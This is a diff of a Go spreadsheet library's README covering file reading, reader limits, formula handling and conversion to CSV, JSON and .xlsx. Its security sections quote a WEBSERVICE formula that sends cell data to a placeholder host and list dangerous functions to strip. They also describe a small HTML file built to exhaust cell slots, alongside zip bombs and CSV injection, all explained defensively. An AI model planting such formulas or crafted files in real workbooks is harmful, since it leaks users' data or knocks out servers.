-### `Convert(output, html, options)`
-
-Converts all tables in an HTML string to one sheet. If the HTML has no table, `Convert` returns `ErrNoTable`. The full HTML string stays in memory. For large exports, use `NewWriter`.
-
-### `Escape(text)`
-
-Replaces `&`, `<`, `>`, `"` and `'` with HTML entities. Use it on each value that you put into the HTML.
-
-### Values
-
-| Function | Excel cell |
-|---|---|
-| `Text(string)` | Text. |
-| `Number(float64)`, `Int(int64)` | A number. |
-| `Bool(bool)` | TRUE or FALSE. |
-| `Date(time.Time)` | A date. Excel shows it with the number format of the cell or the column. |
-| `Empty()` | An empty cell. The zero `Value` is also empty. |
-
-### Errors
-
-| Error | When |
-|---|---|
-| `ErrSheetRowLimit`, `*SheetRowLimitError` | A sheet gets more rows than `MaxRows`. Use `errors.Is` or `errors.As`. The error has the fields `Limit` and `Rows`. |
-| `ErrNoTable` | `Convert` gets HTML without a table. |
-
-## Read files
+### Read files
 
 The reader streams an `.xlsx` file, an `.xls` file, an HTML table file, a SpreadsheetML 2003 file or a tab-separated text file. It gives one row at a time. Memory does not grow with the number of rows. The reader finds the format from the first bytes of the file, not from its name. See [Read an .xls file](#read-an-xls-file) and [Read HTML tables, SpreadsheetML and tab-separated text](#read-html-tables-spreadsheetml-and-tab-separated-text).
 
@@ -495,20 +582,24 @@ A `break` in the loop closes the zip entry. `ReadRows` and `ReadObjects` close t
 
 A `ReadRow` has `Number` (the Excel row number, from 1) and `Values`. Index 0 of `Values` is column A. Each row has a new `Values` slice, so you can keep it. A row has no empty cells at its end.
 
-### Read an .xls file
+`ReadObject` has `Number`, `Keys`, `Values`, `Get(key)` and `Map()`. `Keys` and `Values` have the order of the header. All rows share the `Keys` slice. Do not change it. An empty header gives the column letter, for example `C`. A duplicate header gives `name_2`, `name_3`. Cells after the last header are not in the object. The reader skips rows before the header and rows with no value.
+
+The reader uses one `Value` type for each cell. See [Values](#values).
+
+#### Read an .xls file
 
 An `.xls` file is an Excel 97-2003 file (BIFF8). `OpenWorkbook`, `OpenWorkbookReader`, `OpenWorkbookStream`, `ReadRows` and `ReadObjects` open it with the same code as for an `.xlsx` file. The reader looks at the first bytes of the file and ignores the name, so a file with the wrong extension works. An `.xls` file gives the same values as the same workbook saved as `.xlsx`.
 
-- The format has 65,536 rows and 256 columns for each sheet. The reader gives the same `Number` and the same `BlankRows` rows as for `.xlsx`.
+- The reader gives the same `Number` and the same `BlankRows` rows as for `.xlsx`.
 - The reader does not load the file. It reads the compound file with positional reads, so a path or an `io.ReaderAt` needs no copy.
 - `Sheets` lists worksheets, chart sheets and macro sheets in tab order. `Rows` of a chart sheet or a macro sheet causes `CodeUnsupported`. The reader does not list VBA modules.
-- Excel 5.0 and 95 files (BIFF5) and files with a password cause an error. See [Read errors](#read-errors).
-- Excel writes the cells of an `.xls` sheet in blocks of 32 rows. Other programs can write them in another order. The reader sorts at most 1,024 rows. A file that needs more causes `CodeUnsupported`. Open the file in Excel and save it again.
+- Excel 5.0 and 95 files (BIFF5) and files with a password cause an error. See [Errors](#errors).
+- Excel writes the cells of an `.xls` sheet in blocks of 32 rows. Other programs can write them in another order. The reader sorts a window of rows. A file that needs a larger window causes `CodeUnsupported`. Open the file in Excel and save it again.
 - A string with a lone UTF-16 surrogate gives U+FFFD. JavaScript keeps it.
 
 `XlsToXlsx` makes an `.xlsx` file from an `.xls` sheet. See [From .xls to .xlsx](#from-xls-to-xlsx).
 
-### Read HTML tables, SpreadsheetML and tab-separated text
+#### Read HTML tables, SpreadsheetML and tab-separated text
 
 Many bank, ERP and SAP programs save a report with the name `.xls`. The file is an HTML table, a SpreadsheetML 2003 file (Excel "XML Spreadsheet 2003") or tab-separated text. The same functions open these files. The reader finds the format from the first bytes, so the name does not matter. `Format()` gives `"html"`, `"spreadsheetml"` or `"tsv"`.
 
@@ -546,7 +637,9 @@ for row, err := range workbook.Rows(xlsx.ReadOptions{NoTypes: true}) {
 
 **Tab-separated text.** The file has one sheet, `Sheet1`. A quoted field can hold a tab and a line break. An empty line is an empty row. Comma-separated and semicolon-separated text with an `.xls` name causes `CodeUnsupported`, and the message names `CSVToXlsx`.
 
-**Types.** HTML tables and tab-separated text have no cell types. By default the reader gives types by these rules. Set `ReadOptions.NoTypes` to get text in each cell.
+##### Typing of HTML and tab-separated cells
+
+HTML tables and tab-separated text have no cell types. By default the reader gives types by these rules. Set `ReadOptions.NoTypes` to get text in each cell.
 
 | Text | Value |
 |---|---|
@@ -559,80 +652,9 @@ for row, err := range workbook.Rows(xlsx.ReadOptions{NoTypes: true}) {
 
 The Excel attributes win over these rules: `x:num`, `x:str`, `x:bool` and `x:err`. So do the CSS properties `mso-number-format` and `vnd.ms-excel.numberformat` in a `style` attribute and in a `<style>` element. The format `@` keeps the text. A date format with `x:num` gives a date. The inline style wins over the class, and the class wins over `td` and `th`.
 
-**Limits.** Each buffer of these readers has a hard limit. The work is linear in the size of the file.
-
-| What | Limit | Past the limit |
-|---|---|---|
-| XML nesting | 256 levels | `CodeLimit` |
-| Nested HTML tables | 16 levels | `CodeLimit` |
-| Attributes on a cell tag | 256 | `CodeLimit` |
-| A tag that the reader reads | 1,048,576 bytes | `CodeLimit` |
-| XML token (text or attribute) | 1,048,576 bytes | `CodeBadXML` |
-| Text of one cell | 1,048,576 bytes | `CodeLimit` |
-| Sheets (tables or worksheets) | 4,096 | `CodeLimit` |
-| SpreadsheetML styles, CSS classes | 65,536, 4,096 (more classes give no hint and no error) | `CodeLimit` for styles |
-| Cells in a row, rows in a sheet | 16,384, 1,048,576 | `CodeLimit`, `CodeBadValue` |
-
-An HTML file reads each byte at most 17 times when you read all tables (nesting of 16 levels, and the pass at open). A SpreadsheetML file reads each byte 2 times. `WithMaxUncompressedBytes` counts the bytes that the reader reads from the file in all passes. `WithMaxTextBytes` and `WithMaxTextChars` count the text. `WithMaxSourceBytes` limits the size.
-
-**Cell slots.** A row has one slot for each column up to its last cell, with the empty cells before it. A row with one cell in column XFD has 16,384 slots. The time to give out a row follows the number of slots. This is true for all formats. A file of 180 KB can make hundreds of millions of slots. It has one HTML row with 17 cells of `rowspan="65534"` that cover columns 1 to 16,383, and then 20,000 rows of `<tr><td>1`. `WithMaxCells(limit)` is the hard cap. One counter adds the length of each row that a workbook gives out, across all `Rows` calls and for all formats. Past the limit, the reader stops with `CodeLimit`, and the message names `MaxCells`. Without the option, there is no limit. Set it on a server that reads files from users. The command option is `--max-cells`.
-
 `XlsToXlsx` and the conversions to CSV and JSON read these formats too. See [Convert files](#convert-files).
 
-### Options
-
-| Option | Default | Meaning |
-|---|---|---|
-| `Sheet` | the first sheet | `SheetByName(name)` or `SheetByIndex(index)`. An unknown sheet causes an error that lists the names. |
-| `SerialDates` | `false` | With `true`, a number with a date format stays a number. |
-| `Location` | `time.Local` | The time zone of a date. The same meaning as `Options.Location` of the writer, so write and read give the same time. |
-| `BlankRows` | `false` | With `true`, rows that are not in the file come as rows without values, so `Number` has no gaps. HTML and tab-separated text have no gaps. |
-| `NoTypes` | `false` | HTML tables and tab-separated text only. With `true`, each cell is text. The default gives numbers, `TRUE` and `FALSE`, and ISO dates. See [the rules](#read-html-tables-spreadsheetml-and-tab-separated-text). |
-| `MaxSharedStringBytes` | 268,435,456 | The limit for the shared string table. See below. 0 gives the default. |
-| `HeaderRow` | the first row with a value | `Objects` and `ReadObjects` only. The row number of the header. |
-| `Formulas` | `false` | With `true`, a formula cell of an `.xlsx` or SpreadsheetML sheet gives a formula value with the formula text and the saved result. See [Read formulas](#read-formulas). |
-
-The limits for the inflated bytes, for the size of the source, for the cell text and for the cell slots are not in `ReadOptions`. They apply to a whole workbook. Pass `WithMaxUncompressedBytes(limit)`, `WithMaxSourceBytes(limit)`, `WithMaxTextBytes(limit)` or `WithMaxCells(limit)` to `OpenWorkbook`, `OpenWorkbookReader` or `OpenWorkbookStream`. `ReadRows` and `ReadObjects` take them as last arguments. The limit for the inflated bytes is one budget of real inflated bytes for all zip entries of one open workbook. For an `.xls` file, it counts the bytes that the reader reads from the compound file streams. For an HTML, SpreadsheetML or tab-separated file, it counts the bytes that the reader reads from the file, in all passes. It counts the real bytes, not the sizes in the zip headers, because the sender of a file controls those sizes. A zip entry with a header size above the remaining budget fails at once. Past the budget, the reader stops with `CodeLimit`. A budget of 0 is valid: it refuses every entry that has data. Without the option, there is no limit. Use it for files from users.
-
-`WithMaxSourceBytes(limit)` limits the size of the source for every kind of source: a path, an `io.ReaderAt` and a stream. The copy of a stream to the temporary file stops at the limit, the reader removes the file and the error code is `CodeLimit`. Without the option, there is no limit. A stream source can fill the disk, so set the option on a server that reads files from users.
-
-`WithMaxTextBytes(limit)` limits the total text that the workbook gives out. It counts the UTF-8 bytes of each text cell each time a row gives the cell out. A text cell is a shared string, inline text, the text of a formula or an error text. One counter serves all `Rows` calls of one open workbook, also from different goroutines. A shared string that many cells use counts for each cell. Past the limit, the reader stops with `CodeLimit` and a message that names `MaxTextBytes`. Without the option, there is no limit. `WithMaxUncompressedBytes` counts stream bytes only. It cannot stop a small file with 64,000 cells that point to one string of 32,767 characters. The reader gives out 2.1 billion characters of it. Set `WithMaxTextBytes` on a server that reads files from users.
-
-`WithMaxTextChars(limit)` is the same limit in UTF-16 code units. This is the unit of the option `maxTextChars` of the npm package and of the command option `--max-text-chars`. It costs one scan of each text cell. `WithMaxTextBytes` costs one addition for each text cell. A text of only ASCII characters has the same size in both units. Use the last one of the two options that you pass.
-
-`WithMaxCells(limit)` limits the cell slots that the workbook gives out. See [Read HTML tables, SpreadsheetML and tab-separated text](#read-html-tables-spreadsheetml-and-tab-separated-text).
-
-```go
-workbook, err := xlsx.OpenWorkbook("upload.xlsx", xlsx.WithMaxUncompressedBytes(100<<20), xlsx.WithMaxSourceBytes(50<<20), xlsx.WithMaxTextBytes(200<<20), xlsx.WithMaxCells(10_000_000))
-if err != nil {
-	return err
-}
-defer workbook.Close()
-```
-
-### Values
-
-The reader uses the `Value` type of the writer. Use `Kind()`, `AsText`, `AsNumber`, `AsBool`, `AsTime` and `AsFormula`.
-
-| In the file | You get |
-|---|---|
-| Text (shared, inline or formula text) | `ValueText` |
-| Number | `ValueNumber` |
-| Number with a date or time format | `ValueDate` (a `time.Time`), or `ValueNumber` with `SerialDates` |
-| `TRUE` or `FALSE` | `ValueBoolean` |
-| Error such as `#DIV/0!` | `ValueText` with the error text |
-| Formula | The result that the file saved. With `Formulas`, a `ValueFormula` value. See [Read formulas](#read-formulas). |
-| Empty cell | `ValueEmpty` |
-| SpreadsheetML `Number`, `String`, `Boolean`, `DateTime`, `Error` | A number (a date with a date style), text, a boolean, a date (`SerialDates` gives the serial number), text |
-| HTML and tab-separated text | Text, or a typed value. See [the rules](#read-html-tables-spreadsheetml-and-tab-separated-text). |
-
-A time without a date gives a `time.Time` on 1899-12-30. The 1904 date system works. The reader decodes `_x000D_` escapes and the 5 XML names and numeric references. It does not accept a DTD or custom entities. A text that is not valid UTF-8 gets the character U+FFFD for each wrong byte.
-
-A `Text` value from a shared string points into the shared string table. If you keep it, you keep a chunk of approximately 64 KiB of the table. Copy the text with `strings.Clone` to avoid this.
-
-`ReadObject` has `Number`, `Keys`, `Values`, `Get(key)` and `Map()`. `Keys` and `Values` have the order of the header. All rows share the `Keys` slice. Do not change it. An empty header gives the column letter, for example `C`. A duplicate header gives `name_2`, `name_3`. Cells after the last header are not in the object. The reader skips rows before the header and rows with no value.
-
-### Read formulas
+#### Read formulas
 
 By default, a formula cell gives its saved result. With `Formulas: true` in `ReadOptions`, each formula cell of `Rows`, `Objects`, `ReadRows` and `ReadObjects` gives a value of the kind `ValueFormula`. Other cells do not change.
 
@@ -676,9 +698,8 @@ Rules:
 - A shared formula without a master before it, a bad `ref`, a bad shared index and a bad array range cause `CodeBadValue`. Past a limit, the reader stops with `CodeLimit`.
 - `Objects` and `ReadObjects` use the result of a formula cell in the header row as the key.
 - `XlsxToCSV`, `XlsxToJSON` and `XlsToXlsx` never read formulas, also when you set `Formulas`. They write the saved results, as before. The command line tool has no option for formulas.
-- Without the option, the output and the speed do not change. The benchmark `BenchmarkRead100k` gives the same time and the same allocations as in 0.11.0.
 
-#### Write the formulas again
+##### Write the formulas again
 
 `WriteRows` and `WriteObjects` accept a formula value. Use `Cell{Value: value}`, or put a `FormulaValue` in the object. The writer writes a live formula with its saved result. A read, then a write of the same values keeps the formulas.
 
@@ -710,133 +731,34 @@ Make a formula value yourself with `Formula(text)`, `WithResult(result)` and `Wi
 - A formula value with a text result is text. The writer does not change a text such as `42` to a number, also with `DetectNumbers`. A result such as `#N/A` makes an error cell (`t="e"`).
 - A formula that you write has 8,192 characters at most.
 
-#### Formulas from a file you do not trust
+##### Formulas from a file you do not trust
 
 A formula that you read from a file and write again is a live formula. Excel runs it when a user opens the new file. A formula such as `WEBSERVICE("https://example.com/?"&A1)` or `HYPERLINK(...)` can send data to a server or open a link. The reader never runs a formula, but the new file can.
 
 Before you write formulas from a file you do not trust, check each one. Read the file with `Formulas: true` and look at `Formula`. Remove the cell when the text has a function that you do not allow. Examples are `WEBSERVICE`, `HYPERLINK`, `CALL`, `REGISTER`, `EXEC` or `DDE`, or an external reference such as `[1]Sheet1!A1`. Write `Result` as a plain value instead of the formula value to keep the result and drop the formula.
 
-### Read errors
+### Read files from users
 
-All read errors are `*ReadError`. Use `errors.As`. `Code` is one of `CodeNotZip`, `CodeBadZip`, `CodeBadXLS`, `CodeEncrypted`, `CodeMissingPart`, `CodeBadXML`, `CodeBadValue`, `CodeLimit`, `CodeUnsupported`, `CodeUnknownSheet`, `CodeClosed` and `CodeIO`. The code texts are the same as in the npm package.
+All reader limits are off by default. A server that reads files from users must set them. Set the four limit options together. Choose values for your largest valid file.
 
-| Case | Code |
-|---|---|
-| A file with a password (`.xls` or `.xlsx`) | `CodeEncrypted` |
-| A damaged compound file or a damaged BIFF record | `CodeBadXLS` |
-| A compound file with no Workbook stream | `CodeMissingPart` |
-| Excel 5.0 or 95 (BIFF5), Excel 2.x to 4.x | `CodeUnsupported`, with a message to save the file as `.xlsx` |
-| An XML file that is not SpreadsheetML, an HTML page with no table | `CodeUnsupported` |
-| The main page of an Excel web page with frames, UTF-32 text, an unknown text encoding | `CodeUnsupported` |
-| Comma-separated text | `CodeUnsupported`, with a hint for `CSVToXlsx` |
-| A SpreadsheetML file that is not valid, a DOCTYPE, an entity | `CodeBadXML` |
-| A surrogate reference with no pair, a NUL character in SpreadsheetML | `CodeBadXML` |
-| An HTML file that ends inside a comment, a script or a quoted value | `CodeBadXML` |
-| More than 256 levels of XML, 16 levels of tables, 256 attributes | `CodeLimit` |
-| More than 4,096 sheets, 65,536 styles, a sheet name over 1,024 bytes | `CodeLimit` |
-| A relationship attribute over 4,096 bytes, past `WithMaxCells` | `CodeLimit` |
-| A cell for a row that the reader already gave, with more than 1,024 rows between | `CodeUnsupported` |
-| A file that is none of these | `CodeNotZip`, with the message "The file is not a workbook." |
-
-The reader checks the CRC-32 of each zip entry that it reads to the end. This includes the rest of a sheet after `</sheetData>`. A damaged entry causes `CodeBadZip`. If your loop stops early, the reader does not check the rest of the entry. A wrong option value (a negative `MaxSharedStringBytes` or `HeaderRow`) causes a plain error.
-
-### Memory of the reader
-
-The reader holds one block of 64 KiB of the sheet and one row. It reads the next block when your loop asks for the next row. These parts stay in memory until the sheet or the file ends. Each has a size and a hard limit. Past a limit, the reader stops with a `*ReadError`.
-
-| What | Size | Limit |
-|---|---|---|
-| Shared strings, until `Close()` | The text bytes and 6 bytes for each string, counted. 73.9 bytes of heap for each string of 67 bytes, measured with 100,000 strings | `MaxSharedStringBytes`, 256 MiB |
-| Cell styles | 1 byte for each style | 1,000,000 styles, 65,536 number formats |
-| Zip directory | 163 bytes for each entry, measured (20,000 entries use 3.3 MB) | 20,000 entries, 1,024 bytes in a name |
-| Sheet list and relationships | small | 4,096 sheets, 8,192 relationships |
-| One XML token (text, attribute) | kept only when incomplete at the end of a block | 1,048,576 bytes |
-| One row | 64 bytes for each cell, and its text | 16,384 cells, 64 MiB of text |
-| Shared formulas, only with `Formulas` | 320 bytes for each master, and its text and references, until the last row of the master | 65,536 masters, 32 MiB |
-| One zip entry | 2 buffers of 32 KiB and the inflate state. Nothing grows | stops when it inflates past its declared size |
-| All zip entries together | 1 counter | `WithMaxUncompressedBytes`, no limit by default |
-| Text that the workbook gives out | 1 counter | `WithMaxTextBytes`, no limit by default |
-
-A file with many different strings needs memory for them. Set `MaxSharedStringBytes` higher only when you have the memory. The test `TestReadingManyRowsKeepsTheHeapFlat` reads 200,000 rows and checks that the heap after a garbage collection does not change.
-
-An `.xls` file has the same shared string, style and sheet limits. These parts are also in memory:
-
-| What | Size | Limit |
-|---|---|---|
-| Compound file header | 512 bytes | fixed |
-| List of FAT sectors | 4 bytes for each FAT sector | 65,536 FAT sectors (256 KiB) |
-| FAT | the FAT, or one sector of 512 or 4,096 bytes | in memory when it is 8 MiB or less (a file of 1 GiB or less) |
-| Sector list of the Workbook stream | 4 bytes for each sector of the stream, kept after the first read | the file size divided by 128 |
-| Visited bitset | 1 bit for each sector, for one chain walk | the file size divided by 4,096 |
-| Directory table, only while the file opens | 26 bytes for each entry | 65,536 entries |
-| Mini stream (a Workbook stream below 4,096 bytes) | the stream, kept after the first read | 4,095 bytes |
-| Read buffer | 64 KiB for each read of a sheet | fixed |
-| One record | one carry buffer of 8,228 bytes | 8,224 bytes in a record |
-| Style flags | 1 byte for each style (2 bytes while the pass runs) | 1,000,000 styles |
-| Custom number formats, only while the pass runs | a map | 65,536 formats |
-| Row presence | 8 KiB | fixed |
-| Sort window | 1,024 rows of 256 values, and their text | 1,024 pending rows, 64 MiB of text |
-| Nested substreams | a counter | 16 levels |
-| All streams together | 1 counter | `WithMaxUncompressedBytes`, no limit by default |
-
-The reader walks each chain of the compound file one time and keeps the list. A seek to a sheet is an index into the list. Each chain walk has a visited bitset, so a loop in a damaged file causes `CodeBadXLS` at once. A damaged file cannot make the reader walk a chain again for each sector, for each sheet or for each `Rows` call. The work is linear in the file size. Tests count the reads for a mini stream behind a long, jumping chain, for 3,000 seeks and for 4,096 sheets. `FuzzXLS` runs mutated files through the reader. The test `TestReadingManyXlsRowsKeepsTheHeapFlat` reads 262,144 rows and checks that the heap does not change.
-
-HTML, SpreadsheetML and tab-separated files keep these parts in memory:
-
-| What | Size | Limit |
-|---|---|---|
-| Sheet ranges | 16 bytes for each sheet | 4,096 sheets |
-| SpreadsheetML date styles | the ids of the date styles | 65,536 styles |
-| CSS classes | a small map | 4,096 classes, 1,048,576 bytes of `<style>` text |
-| `rowspan` state | 64 KiB, made at the first `rowspan` | fixed |
-| One block and one token | 64 KiB and the token that is not complete | 1,048,576 bytes |
-| One row | 64 bytes for each cell, and its text | 16,384 cells, 64 MiB of text |
-
-The tests read 262,144 rows of HTML, SpreadsheetML and tab-separated text with a 48 MB heap limit. The heap after a garbage collection does not change. Other tests read 1,000,000 tiny cells in 100,000 rows and a 50 MB `data:` URI. They read an unclosed comment, script or style of 40 MB and 100,000 nested `<div>` tags. They read an HTML row of 16,384 cells with a `rowspan` of 65,534.
-
-Each sheet has a byte range in the Workbook stream. At open, the reader checks that the sheet offsets are different, inside the stream and after the end of the workbook globals. Else it stops with `CodeBadXLS`. The range of a sheet ends at the start of the next sheet in offset order, or at the end of the stream. A sheet that runs past its range causes `CodeBadXLS` when you read it. The ranges do not overlap. Thus a loop over all sheets reads each byte of the Workbook stream one time at most, also for a damaged file with 4,096 sheets. Files that Excel and SheetJS write are not affected. Set `WithMaxUncompressedBytes` to limit the total number of bytes that one workbook reads.
-
-### Speed
-
-`bench/read` reads a file and prints the time and the peak memory. These numbers come from the files that `bench/compare/read.js` of the npm package makes: 5 columns, 1,000,000 rows. The first file has no shared strings. The second file comes from `exceljs` and has approximately 2,000,000 different strings. Each number is the median of 3 runs on Windows 10 (AMD Ryzen 5 4600H) with Go 1.27. The peak memory is the peak working set of the process.
-
-| File | 100,000 rows | Peak memory | 1,000,000 rows | Peak memory |
-|---|---|---|---|---|
-| Plain (no shared strings) | 0.27 s | 12 MB | 2.7 s | 15 MB |
-| Shared strings | 0.24 s | 19 MB | 2.4 s | 115 MB |
-
-Run it:
-
-```sh
-go run ./bench/read file.xlsx
-go test -run '^$' -bench Read -benchmem
+```go
+workbook, err := xlsx.OpenWorkbook("upload.xlsx", xlsx.WithMaxUncompressedBytes(100<<20), xlsx.WithMaxSourceBytes(50<<20), xlsx.WithMaxTextBytes(200<<20), xlsx.WithMaxCells(10_000_000))
+if err != nil {
+	return err
+}
+defer workbook.Close()
 ```
 
-The next numbers come from the `.xls` files that the npm script `bench/compare/read-xls.js` makes with SheetJS. They have 5 columns and 65,536 rows for each sheet (the most that the format allows), with text in LABEL records. Each number is the median of 3 runs on the same machine. The peak memory is the peak working set of the process.
+- A stream goes to a temporary file. The copy uses disk, not memory. `WithMaxSourceBytes` stops the copy with `CodeLimit`. The reader removes the file.
+- The four options stop a zip bomb, a file that repeats one long string in many cells, and a file that makes many cell slots. See [Read options](#read-options) for each one.
+- The command line has the options `--max-source-bytes`, `--max-uncompressed-bytes`, `--max-text-chars` and `--max-cells`. See [Command line options](#command-line-options).
+- **Cell slots.** A row has one slot for each column up to its last cell, with the empty cells before it. A row with one cell in column XFD has 16,384 slots. The time to give out a row follows the number of slots. This is true for all formats. A file of 180 KB can make hundreds of millions of slots. It has one HTML row with 17 cells of `rowspan="65534"` that cover columns 1 to 16,383, and then 20,000 rows of `<tr><td>1`. `WithMaxCells(limit)` is the hard cap. One counter adds the length of each row that a workbook gives out, across all `Rows` calls and for all formats. Past the limit, the reader stops with `CodeLimit`, and the message names `MaxCells`. Without the option, there is no limit. Set it on a server that reads files from users. The command option is `--max-cells`.
+- **Safety of the text formats.** The reader never opens another file and never uses the network. It has no entity table, so a billion laughs file has nothing to expand. A DOCTYPE or an entity declaration causes `CodeBadXML`. The tests and the limits are in [Memory of the reader for HTML, SpreadsheetML and tab-separated text](#memory-of-the-reader-for-html-spreadsheetml-and-tab-separated-text).
+- A formula that you read from a file and write again is a live formula. Check it first. See [Formulas from a file you do not trust](#formulas-from-a-file-you-do-not-trust).
+- **CSV injection.** Use `EscapeFormulas` when people open the CSV in a spreadsheet program and the text comes from users. See [From .xlsx to CSV](#from-xlsx-to-csv).
+- A text that starts with `=` is always text in `CSVToXlsx` and `JSONToXlsx`. A text such as `=1+1` in `WriteObjects` stays data. A map in `WriteObjects`, for example one with the key `formula`, becomes JSON text. Thus data from your users cannot put a formula into the file.
 
-| File | Rows | Seconds | Peak memory |
-|---|---|---|---|
-| 1 sheet | 65,536 | 0.08 s | 12 MB |
-| 16 sheets | 1,048,576 | 1.26 s | 17 MB |
-
-```sh
-go run ./bench/read /tmp/xlsx-compare-read-xls-plain-1.xls
-go test -run '^$' -bench ReadXls -benchmem
-```
-
-The next numbers come from the files that `bench/compare/read-text.js` of the npm package makes: 10 columns, with text, numbers, dates and booleans. Each number is the median of 3 runs on the same machine.
-
-| File | Rows | Seconds | Peak memory |
-|---|---|---|---|
-| HTML table, 53.7 MB | 262,144 | 1.41 s | 13 MB |
-| HTML table, 217.2 MB | 1,048,576 | 5.63 s | 13 MB |
-| SpreadsheetML 2003, 596.6 MB | 1,048,576 | 4.95 s | 13 MB |
-
-```sh
-go run ./bench/read bench-html-1048576.html
-```
-
-## Convert files
+### Convert files
 
 Four functions convert between a workbook file and CSV or JSON. A workbook file is .xlsx, .xls, an HTML table file, a SpreadsheetML 2003 file or tab-separated text. They stream. Memory does not grow with the number of rows. Each input buffer has a hard limit. A slow destination slows the source, because each function waits for `Write` before it reads more input.
 
@@ -898,16 +820,9 @@ func (w *Workbook) ToXlsx(dst io.Writer, options XlsToXlsxOptions) (Result, erro
 - `XlsxToCSVOptions`, `XlsxToJSONOptions` and `XlsToXlsxOptions` have the field `Open []OpenOption` for `WithMaxUncompressedBytes`, `WithMaxSourceBytes`, `WithMaxTextBytes` and `WithMaxCells`.
 - The functions that read a workbook accept an `.xlsx` file, an `.xls` file, an HTML table file, a SpreadsheetML 2003 file and a tab-separated text file. They find the format from the first bytes. `ReadOptions.NoTypes` gives text for HTML and tab-separated cells.
 
-### From .xlsx to CSV
+#### From .xlsx to CSV
 
-`XlsxToCSVOptions` embeds `ReadOptions` (`Sheet`, `SerialDates`, `Location`, `BlankRows`, `MaxSharedStringBytes`) and has these fields:
-
-| Field | Default | Meaning |
-|---|---|---|
-| `Delimiter` | `,` | One character. It cannot be `"`, CR or LF. |
-| `EOL` | `"\r\n"` | `"\r\n"` (RFC 4180) or `"\n"`. |
-| `BOM` | `false` | `true` writes the UTF-8 byte order mark, so that Excel opens the file as UTF-8. |
-| `EscapeFormulas` | `false` | `true` puts a `'` before a text that starts with `=`, `+`, `-`, `@`, a tab or a CR. |
+The options are in [XlsxToCSVOptions](#xlsxtocsvoptions).
 
 - A field has quotes when it contains the delimiter, `"`, CR or LF, or has a space at the start or at the end. A `"` becomes `""`. A number, a date or a boolean also gets quotes when its text contains the delimiter, for example a decimal point as the delimiter. The npm package does not do this.
 - A number has the same text as `String(number)` in JavaScript. A boolean is `TRUE` or `FALSE`. An empty cell is empty. A date is `YYYY-MM-DD` when the time is 00:00:00.000, and `YYYY-MM-DD HH:MM:SS` when it is not. Milliseconds follow (`.mmm`) only when they are not zero. The time zone is `Location` (`time.Local` by default). With `SerialDates`, a date cell gives its serial number.
@@ -915,108 +830,41 @@ func (w *Workbook) ToXlsx(dst io.Writer, options XlsToXlsxOptions) (Result, erro
 - A row that is missing in the file is not written. With `BlankRows` it is an empty line.
 - **Use `EscapeFormulas` when people open the CSV in a spreadsheet program and the text comes from users.** A program runs a text such as `=HYPERLINK(...)` as a formula (CSV injection). It changes the text, so it is off by default. Numbers are not changed, so `-5` stays `-5`.
 
-### From .xlsx to JSON
+#### From .xlsx to JSON
 
-`XlsxToJSONOptions` embeds `ReadOptions` and has these fields:
-
-| Field | Default | Meaning |
-|---|---|---|
-| `Format` | `FormatJSON` | `FormatJSON` is one array of objects, written as `[\n{...},\n{...}\n]`. `FormatNDJSON` is one object on each line. |
-| `Rows` | `RowsAsObjects` | `RowsAsObjects` uses the header row for the keys. `RowsAsArrays` writes the values of each row as an array. |
-| `HeaderRow` (in `ReadOptions`) | the first row with a value | The row number of the header row. |
+The options are in [XlsxToJSONOptions](#xlsxtojsonoptions).
 
 The keys keep the order of the header. A key such as `"2024"` does not move to the front. A date is the same text as in the CSV output. A number that JSON cannot hold (`Infinity`) causes `ConvertBadValue`. `Rows` in the summary counts the objects, without the header row.
 
-### From .xls to .xlsx
+#### From .xls to .xlsx
 
 `XlsToXlsx` copies the values of one sheet of an `.xls` file (or any other file that `OpenWorkbook` reads) to a new `.xlsx` file, row by row. Memory does not grow with the number of rows. It copies text, numbers, true/false values and dates. A formula gives its saved result. An error value such as `#DIV/0!` becomes text. It copies no formulas, styles, merged cells, charts or other sheets. A date before 1900-03-01 and a time without a date become text, because the writer cannot store them as a date.
 
-`XlsToXlsxOptions` embeds `ReadOptions` (`Sheet`, `SerialDates`, `Location`, `MaxSharedStringBytes`) and has these fields:
-
-| Field | Default | Meaning |
-|---|---|---|
-| `Writer` | none | The `Options` of the writer, for example `SheetName`, `MaxRows` and `ColumnWidths`. `DetectNumbers` has no effect. |
-| `NoHeader` | `false` | By default, the first row is the header row. It is bold, and it stays on the screen when you scroll. |
-| `SheetOverflow` | `OverflowError` | `OverflowNewSheet` continues on a new sheet and repeats the header row. |
-| `Open` | none | `WithMaxUncompressedBytes`, `WithMaxSourceBytes`, `WithMaxTextBytes` and `WithMaxCells`. |
+The options are in [XlsToXlsxOptions](#xlstoxlsxoptions).
 
 - The new sheet has the name of the source sheet, unless you set `Writer.SheetName`. A source name that `.xlsx` cannot hold (for example an empty name) causes `CodeBadXLS` (`CodeBadXML` for an `.xlsx` or SpreadsheetML source). Set `Writer.SheetName` then.
 - A row that is missing in the source stays missing, so the row numbers do not change. The new file has no XML for a missing row or for an empty cell. Its size follows the number of cells in the source. A sheet with one cell in row 65,536 does not make 65,535 padded rows. When `OverflowNewSheet` starts a new sheet, it drops the rest of the gap of skipped rows. The next row goes to the top of the new sheet. A file with a cell in row 1 and a cell in row 65,536 and `MaxRows` 2 gives 2 sheets.
 - `Location` is the time zone for the read and for the write. If `ReadOptions.Location` is nil, the function uses `Writer.Location`, then `time.Local`.
 
-### From CSV to .xlsx
+#### From CSV to .xlsx
 
-`CSVToXlsxOptions` has the field `Writer` (the writer `Options`: `SheetName`, `ColumnWidths`, `FreezeRows`, `MaxRows`, `Location`, and so on). `Writer.DetectNumbers` is not used, because `NoTypes` sets it. The other fields are:
-
-| Field | Default | Meaning |
-|---|---|---|
-| `Delimiter` | `"auto"` | One character, or `"auto"`. `"auto"` counts `,`, `;`, tab and `\|` outside quotes in the first line (65,536 characters at most) and takes the most frequent. With no match, it uses a comma. |
-| `Encoding` | `"utf8"` | Also `"latin1"` and `"utf16le"`. The parser drops a byte order mark at the start. |
-| `NoHeader` | `false` | By default, the first record is the header row. It is bold and frozen (`FreezeRows: 1`, unless you set `Writer.FreezeRows`). |
-| `NoTypes` | `false` | By default, numbers, dates and `TRUE` and `FALSE` get types. With `true`, all cells are text. |
-| `SheetOverflow` | `OverflowError` | `OverflowError` returns `*SheetRowLimitError` when a sheet is full. `OverflowNewSheet` continues on `Sheet1 (2)`, `Sheet1 (3)` and so on, and repeats the header row. |
-| `KeepEmptyLines` | `false` | By default, lines without any character are not rows. `""` is not an empty line. |
+The options are in [CSVToXlsxOptions](#csvtoxlsxoptions).
 
 - The parser follows RFC 4180: quoted fields, `""`, CR, LF and CRLF line ends, and line ends inside quotes. A character after a closing quote becomes text (`"ab"cd` is `abcd`).
